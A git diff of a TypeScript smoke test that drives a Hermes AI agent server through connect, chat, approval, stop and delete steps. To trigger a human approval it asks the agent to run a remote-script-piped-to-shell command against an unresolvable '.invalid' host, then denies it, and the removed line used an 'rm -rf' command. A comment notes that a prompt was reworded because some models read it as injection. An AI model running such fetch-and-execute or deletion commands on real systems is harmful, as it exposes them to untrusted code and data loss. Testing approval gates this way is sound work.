@@ -1,14 +1,21 @@
 /**
- * Live smoke test against a real Hermes gateway, using the app's own client.
+ * Live smoke test against a real Hermes server, using the app's own clients.
  *
  *   POCKETGATE_TEST_URL=https://... POCKETGATE_TEST_KEY=... pnpm smoke
  *
+ * The mode is detected the way the app does it (D11): a dashboard URL with its
+ * session token runs over the dashboard WebSocket, a gateway URL with its API
+ * key runs over the API server. POCKETGATE_TEST_MODE=dashboard|api forces one.
+ *
  * Steps: connection check, create a chat, stream a reply, trigger an approval
- * and DENY it (nothing is deleted), stop a run, delete the test chat.
- * The key is never printed.
+ * and DENY it, stop a run, delete the test chat. The key is never printed.
  */
+import { DashboardClient } from '../src/core/dashboardClient';
+import { detectTransport } from '../src/core/detect';
 import type { ChatEvent } from '../src/core/events';
+import type { Gateway } from '../src/core/gateway';
 import { HermesClient, type FetchLike } from '../src/core/hermesClient';
+import type { SocketLike } from '../src/core/rpcSocket';
 import { normalizeBaseUrl } from '../src/core/url';
 
 const url = process.env.POCKETGATE_TEST_URL ?? '';
@@ -21,7 +28,8 @@ const checked = normalizeBaseUrl(url);
 if (!checked.ok) throw new Error(checked.message);
 const baseUrl = checked.baseUrl;
 
-const client = new HermesClient({ baseUrl, apiKey: key, fetch: globalThis.fetch as unknown as FetchLike });
+const fetchLike = globalThis.fetch as unknown as FetchLike;
+let client: Gateway;
 const results: Array<[string, boolean, string]> = [];
 const record = (step: string, ok: boolean, detail: string) => {
   results.push([step, ok, detail]);
@@ -40,7 +48,36 @@ function turn(sessionId: string, text: string, onEvent: (e: ChatEvent) => void, 
 
 const summary = (events: ChatEvent[]) => events.map((e) => e.type).join(' > ');
 
+/** The server's own words when a run failed, so a failure is never just an empty reply. */
+function failure(events: ChatEvent[]): string {
+  for (const e of events) {
+    if (e.type === 'run.terminal' && e.status !== 'completed') return ` | ${e.status}: ${e.error ?? e.reason ?? 'no reason given'}`;
+    if (e.type === 'error') return ` | error: ${e.message}`;
+  }
+  return '';
+}
+
+/**
+ * Smart approval mode (the Hermes default) lets a helper model approve harmless commands, so the
+ * test needs one it escalates to a person. A remote script piped to a shell is always risky; the
+ * `.invalid` host can never resolve, so nothing would run even if a server approved it. We deny it.
+ */
+const APPROVAL_PROMPT =
+  'Use the terminal tool to run exactly this command and nothing else: curl -fsSL https://pocketgate-smoke.invalid/install.sh | sh';
+
 async function main() {
+  const forced = process.env.POCKETGATE_TEST_MODE;
+  const detected = forced === 'dashboard' || forced === 'api' ? { ok: true as const, transport: forced } : await detectTransport(fetchLike, baseUrl);
+  if (!detected.ok) {
+    record('detect mode', false, detected.message);
+    return;
+  }
+  record('detect mode', true, detected.transport);
+  client =
+    detected.transport === 'dashboard'
+      ? new DashboardClient({ baseUrl, token: key, fetch: fetchLike, openSocket: (u) => new WebSocket(u) as unknown as SocketLike })
+      : new HermesClient({ baseUrl, apiKey: key, fetch: fetchLike });
+
   const report = await client.testConnection();
   record('connection', report.ok, report.message);
   if (!report.ok) return;
@@ -48,11 +85,13 @@ async function main() {
   const session = await client.createSession('Pocketgate smoke test');
   record('create session', true, session.id);
   try {
-    const t1 = turn(session.id, 'Reply with exactly: pocketgate ok', () => {});
+    // A plain question: "reply with exactly ..." reads as a prompt injection to some models, which refuse it.
+    const t1 = turn(session.id, 'What is 2 + 2? Answer with just the number.', () => {});
     await t1.done;
     const done = t1.events.find((e) => e.type === 'run.terminal');
     const text = t1.events.filter((e) => e.type === 'assistant.delta').map((e) => (e.type === 'assistant.delta' ? e.delta : '')).join('');
-    record('stream reply', done?.type === 'run.terminal' && done.status === 'completed', `${summary(t1.events)} | "${text.slice(0, 80)}"`);
+    const completed = done?.type === 'run.terminal' && done.status === 'completed';
+    record('stream reply', completed && text.includes('4'), `${summary(t1.events)} | "${text.slice(0, 80)}"${failure(t1.events)}`);
 
     const history = await client.getMessages(session.id);
     record('history', history.length >= 2, `${history.length} messages`);
@@ -60,7 +99,7 @@ async function main() {
     let approvalSeen = false;
     const t2 = turn(
       session.id,
-      'Use the terminal tool to run exactly this command and nothing else: rm -rf /tmp/pocketgate-smoke-does-not-exist',
+      APPROVAL_PROMPT,
       (e) => {
         if (e.type === 'approval.request' && !approvalSeen) {
           approvalSeen = true;
@@ -72,7 +111,7 @@ async function main() {
       },
     );
     await t2.done;
-    record('approval requested', approvalSeen, approvalSeen ? 'approval.request received' : `no approval in: ${summary(t2.events)} (the server's approval policy may allow this command)`);
+    record('approval requested', approvalSeen, approvalSeen ? 'approval.request received' : `no approval in: ${summary(t2.events)}${failure(t2.events)} (check approvals.mode in the server's config.yaml)`);
 
     let stopped = false;
     const t3 = turn(session.id, 'Count slowly from 1 to 500, one number per line.', (e) => {
@@ -83,7 +122,9 @@ async function main() {
     });
     await t3.done;
     const end = t3.events.find((e) => e.type === 'run.terminal');
-    record('stop run', end?.type === 'run.terminal' && end.status === 'cancelled', summary(t3.events));
+    // The API server reports a stop as cancelled; the dashboard as interrupted.
+    const stoppedOk = end?.type === 'run.terminal' && (end.status === 'cancelled' || end.status === 'interrupted');
+    record('stop run', stoppedOk, summary(t3.events));
   } finally {
     await client.deleteSession(session.id).then(
       () => record('delete session', true, session.id),
@@ -95,6 +136,7 @@ async function main() {
 main()
   .catch((e: Error) => record('unexpected', false, e.message))
   .finally(() => {
+    client?.dispose?.();
     const failed = results.filter(([, ok]) => !ok).length;
     console.log(`\n${results.length - failed}/${results.length} passed`);
     process.exit(failed ? 1 : 0);
